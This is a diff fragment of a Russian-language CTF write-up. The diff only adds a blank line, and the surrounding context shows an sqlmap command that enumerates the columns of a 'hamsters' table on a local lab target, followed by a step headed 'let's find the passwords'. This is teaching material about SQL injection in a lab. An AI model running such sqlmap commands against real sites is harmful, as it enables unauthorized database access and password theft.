@@ -39,6 +39,7 @@ Boolean-based blind, Error-based, Union query-based, Stacked queries, Time-based
 Посмотрим, какие там есть колонки:
 
 `python2 sqlmap.py -u http://127.0.0.1/ctf/tasks/inv/index.php --cookie="PHPSESSID=ocdvlorucml5rvqvbct8696427" --forms -p from --dbms=MySQL --columns -T hamsters -D sqli`
+
 ![](https://leto50g.storage.yandex.net/rdisk/94d13bb35cf990dec2d38bda1217a5643e6bde8ea32c9d8634466e1061e72af0/inf/2WNO52FomWtzOY-xlLK2-oTgqpesGxEfpi15fTPNbai6QlCoL-w78VbnolcrmaBei_9w1YffpPO6xTe_G2mKJg==?uid=0&filename=2015-05-16%2003-15-41%20%D0%90%D0%B4%D0%BC%D0%B8%D0%BD%D0%B8%D1%81%D1%82%D1%80%D0%B0%D1%82%D0%BE%D1%80%20%20C%20%20Windows%20system32%20cmd.exe.png&disposition=inline&hash=&limit=0&content_type=image%2Fpng&tknv=v2&rtoken=22c9b0f794409ec7bdec3f28ce78f66d&force_default=no)
 Найдем пароли:
 
